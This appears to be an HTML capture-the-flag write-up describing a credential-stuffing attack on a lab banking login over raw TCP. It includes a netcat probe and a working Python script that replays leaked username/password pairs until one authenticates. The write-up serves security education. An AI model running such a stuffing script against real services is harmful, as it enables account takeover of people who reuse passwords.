@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Credential Stuffing — Writeup — Dos Vathanak Botra</title>
+<meta name="description" content="Replaying a leaked username/password list against a raw-TCP banking login — and the debugging path to a reliable success test. A CyLab web-exploitation writeup.">
+<link rel="stylesheet" href="../../css/base.css?v=20261109-readable-type">
+<link rel="stylesheet" href="../../css/nav.css?v=20261109-readable-type">
+<link rel="stylesheet" href="../../css/footer.css?v=20261109-readable-type">
+<link rel="stylesheet" href="../../css/animations.css?v=20261109-cyber-layout">
+<link rel="stylesheet" href="../../css/responsive.css?v=20261109-cyber-layout">
+<link rel="stylesheet" href="../writeups.css?v=20261109-readable-type">
+<script src="../../js/fx-head.js?v=20261109-cyber-layout"></script>
+<link rel="stylesheet" href="../../css/site.css?v=20261109-readable-type">
+<link rel="icon" href="../../assets/favicon.svg" type="image/svg+xml">
+</head>
+<body class="page-article">
+<a class="skip-link" href="#main-content">Skip to content</a>
+<div class="fx-cube-cap" aria-hidden="true"></div>
+
+<div class="grid-bg"></div>
+<div class="scanlines"></div>
+
+<nav id="navbar" aria-label="Main navigation">
+  <a href="../../index.html" class="nav-logo" aria-label="ZEUS home"><span class="brand-mark zeus-emblem" aria-hidden="true"><span class="zeus-glyph">Z</span><span class="zeus-word">ZEUS</span></span><span class="zeus-expansion">Zone for Exploration and<br>Understanding of Security</span></a>
+  <ul class="nav-links" id="navLinks">
+    <li><a href="../../index.html" >Explore</a></li>
+    <li><a href="../../about.html" >About the author</a></li>
+    <li><a href="../../about.html#contact">Contact</a></li>
+  </ul>
+  <div class="nav-right">
+    <button class="theme-toggle" id="themeToggle" onclick="toggleTheme()" aria-label="Toggle light and dark theme"><span id="themeLabel">Dark</span><span aria-hidden="true">◐</span></button>
+    <button type="button" class="hamburger" id="hamburger" onclick="toggleMenu()" aria-label="Open navigation" aria-controls="navLinks" aria-expanded="false"><span></span><span></span><span></span></button>
+  </div>
+</nav>
+
+<main id="main-content" class="wu-main wu-article">
+  <a href="../../index.html" class="wu-back">← All writeups</a>
+
+  <div class="wu-report-head">
+    <span class="badge cat-web">Web Exploitation</span>
+    <span class="diff diff-medium">Medium</span>
+  </div>
+  <h1 class="wu-page-title">Credential Stuffing</h1>
+  <p class="wu-meta-line"><b>CyLab 2026</b> · Web Exploitation · Medium</p>
+
+  <dl class="wu-glance reveal">
+    <div><dt>Technique</dt><dd>Credential stuffing (password reuse)</dd></div>
+    <div><dt>Target</dt><dd>Raw-TCP login, 1500 leaked pairs</dd></div>
+    <div><dt>Tools</dt><dd>Python sockets, netcat</dd></div>
+    <div><dt>Key lesson</dt><dd>Test success positively, not by absence</dd></div>
+  </dl>
+
+  <div class="wu-flag-wrap">
+    FLAG&nbsp; <span class="wu-flag-redacted">✓ captured — flag redacted</span>
+
+  </div>
+
+  <!-- Attack Chain -->
+  <div class="wu-kill-chain">
+    <div class="wu-kill-chain-title">Attack Chain</div>
+    <div class="wu-chain">
+      <div class="wu-chain-box" data-phase="recon"><span class="step-name">Recon</span><span class="step-detail">protocol framing, 1-attempt/connection</span></div>
+      <div class="wu-chain-arrow">→</div>
+      <div class="wu-chain-box" data-phase="credential"><span class="step-name">Credential Stuffing</span><span class="step-detail">1500 leaked pairs replayed</span></div>
+      <div class="wu-chain-arrow">→</div>
+      <div class="wu-chain-box" data-phase="exploit"><span class="step-name">Reliability Fix</span><span class="step-detail">sequential, read-to-close</span></div>
+      <div class="wu-chain-arrow">→</div>
+      <div class="wu-chain-box" data-phase="impact"><span class="step-name">Valid Login</span><span class="step-detail">flag captured</span></div>
+    </div>
+  </div>
+
+  <!-- MITRE ATT&CK Framework -->
+  <div class="wu-mitre-table">
+    <h2 style="border-left: 3px solid var(--green); padding-left: 0.85rem; color: var(--text); margin-bottom: 1rem;">MITRE ATT&CK Mapping</h2>
+    <table class="wu-table">
+      <thead>
+        <tr>
+          <th>Tactic</th>
+          <th>Technique</th>
+          <th>ID</th>
+          <th>Evidence</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><strong>Credential Access</strong></td>
+          <td>Brute Force: Credential Stuffing</td>
+          <td><a href="https://attack.mitre.org/techniques/T1110/004/" target="_blank" style="color: var(--cyan);">T1110.004</a></td>
+          <td>Replayed 1500 leaked <code>username;password</code> pairs against the login</td>
+        </tr>
+        <tr>
+          <td><strong>Initial Access</strong></td>
+          <td>Valid Accounts</td>
+          <td><a href="https://attack.mitre.org/techniques/T1078/" target="_blank" style="color: var(--cyan);">T1078</a></td>
+          <td>One reused pair authenticated, granting access to the account</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <!-- Vulnerability Analysis -->
+  <div class="wu-vuln-analysis">
+    <h3>Vulnerability Analysis</h3>
+    <p><strong>Root Cause:</strong> The login has no real lockout or throttling on failed attempts — only an incidental concurrency cap unrelated to abuse prevention — so a leaked credential list can be replayed to completion.</p>
+    <ul style="color: var(--text2); margin-left: 1.3rem;">
+      <li><strong>CWE-307: Improper Restriction of Excessive Authentication Attempts</strong> — No account lockout or rate limiting stopped 1500 sequential login attempts</li>
+    </ul>
+    <p style="margin-top: 1rem;"><strong>Severity:</strong> No CVSS score applies — this is a lab-built login service, not a scored vulnerability in a shipped product. The practical effect is account takeover whenever a user reuses a breached password.</p>
+    <p><strong>References:</strong>
+      <br><a href="https://cwe.mitre.org/data/definitions/307.html" class="cve-link" target="_blank">CWE-307</a>
+    </p>
+  </div>
+
+  <div class="wu-body">
+    <h2>Summary</h2>
+    <p>The challenge hands you 1500 leaked <code>username;password</code> pairs and one login — a raw-TCP “Online Banking Service” that prompts for a username then a password. Try every pair until one authenticates; the logged-in account prints the flag. Simple in theory — the interesting part was making the automation <em>reliable</em>.</p>
+    <div class="wu-insight"><p>The whole attack only works because people reuse passwords across sites. Credential stuffing is replaying one site's breach against another.</p></div>
+    <h2>Recon</h2>
+    <p>The dump is semicolon-separated, 1500 lines. The service is raw TCP (not HTTP): it prints <code>Username:</code> / <code>Password:</code>, and a failed attempt ends with <code>Invalid username or password</code>, then the server closes the connection — one attempt per connection.</p>
+    <div class="wu-code">
+      <div class="wu-code-head"><span>shell</span><button class="wu-copy">copy</button></div>
+<pre><code>printf '\n' | nc xebec.cylabacademy.net 44232
+# Welcome to the Online Banking Service!
+# Username: Password:</code></pre>
+    </div>
+    <h2>The debugging path</h2>
+    <p>My first two versions worked on the wrong assumptions. Fixing them is the real lesson:</p>
+    <ol>
+      <li><strong>False positive.</strong> v1 treated <em>“no ‘Invalid’ in the reply”</em> as success. Under parallel load, a <code>recv</code> timed out before the reply arrived → empty text → false hit (<code>riva:trent</code>, which a manual check disproved).</li>
+      <li><strong>Stall at exactly 300.</strong> With concurrent workers it froze at ~300 attempts every run. It looked like a rate limit — but timing 12 rapid <em>sequential</em> connections showed all were fast (~0.6s each). So it was a <strong>concurrency</strong> cap, not a per-attempt limit.</li>
+      <li><strong>Fix:</strong> go fully sequential, and read until the server closes the socket so every reply is complete before judging it.</li>
+    </ol>
+    <h2>The working stuffer</h2>
+    <div class="wu-code">
+      <div class="wu-code-head"><span>python</span><button class="wu-copy">copy</button></div>
+<pre><code>def one_try(u, p, timeout=12):
+    s = socket.socket(); s.settimeout(timeout); s.connect((HOST, PORT))
+    s.sendall((u + "\n" + p + "\n").encode())
+    data = b""
+    while True:
+        try: chunk = s.recv(4096)
+        except socket.timeout: break
+        if not chunk: break                 # server closed = complete reply
+        data += chunk
+        if b"Invalid username or password" in data: break
+    s.close(); return data.decode(errors="replace")
+
+for u, p in pairs:                           # one connection at a time
+    txt = one_try(u, p)
+    if "Invalid username or password" not in txt and "Password:" in txt:
+        print("HIT", u, p); break            # real, complete success reply</code></pre>
+    </div>
+    <h2>Result</h2>
+    <p>A few hundred pairs in, one leaked pair authenticated:</p>
+    <div class="wu-code">
+      <div class="wu-code-head"><span>text</span><button class="wu-copy">copy</button></div>
+<pre><code>Authenticating...
+Welcome &lt;user&gt;!
+&lt;flag redacted&gt;</code></pre>
+    </div>
+    <h2>Takeaways</h2>
+    <ul>
+      <li><strong>Test success positively.</strong> “No error” isn't “success” — a timeout looks identical. Require a real success marker.</li>
+      <li><strong>Read until the server closes</strong> for one-shot TCP protocols, or you get truncated, ambiguous data.</li>
+      <li><strong>Diagnose before assuming.</strong> One timing test disproved the “rate limit” theory and pointed at the real concurrency cap.</li>
+      <li><strong>The flag spells out the moral:</strong> don't reuse credentials.</li>
+    </ul>
+
+  </div>
+
+  <!-- References & Standards Alignment -->
+  <div class="wu-references">
+    <h3>References & Standards</h3>
+    <ul>
+      <li class="ref-category">MITRE Framework</li>
+      <li><a href="https://attack.mitre.org/" target="_blank">MITRE ATT&CK — Adversary Tactics, Techniques, and Common Knowledge</a></li>
+
+      <li class="ref-category">Common Weakness Enumeration</li>
+      <li><a href="https://cwe.mitre.org/data/definitions/307.html" target="_blank">CWE-307: Improper Restriction of Excessive Authentication Attempts</a></li>
+
+      <li class="ref-category">Security Guidance</li>
+      <li><a href="https://cheatsheetseries.owasp.org/cheatsheets/Credential_Stuffing_Prevention_Cheat_Sheet.html" target="_blank">OWASP Credential Stuffing Prevention Cheat Sheet</a></li>
+      <li><a href="https://owasp.org/www-project-top-ten/" target="_blank">OWASP Top 10 — Most Critical Web Application Security Risks</a></li>
+    </ul>
+  </div>
+</main>
+
+<footer>
+  <div class="footer-name">DOS VATHANAK BOTRA</div>
+  <div class="footer-copy">© 2025 Dos Vathanak Botra. All rights reserved. · Adelaide, South Australia</div>
+  <div class="footer-links"><a href="../../index.html">Explore writeups</a><a href="../../about.html">About the author</a><a href="../../about.html#contact">Contact</a></div>
+</footer>
+
+<script src="../../js/theme.js?v=20261109-readable-type"></script>
+<script src="../../js/nav.js?v=20261109-cyber-layout"></script>
+<script src="../../js/fx.js?v=20261109-cyber-layout"></script>
+<script src="../writeups.js?v=20261109-cyber-layout"></script>
+<script src="../../js/analytics.js?v=20261109-cyber-layout"></script>
+<script src="../../js/site.js?v=20261109-cyber-layout"></script>
+</body>
+</html>
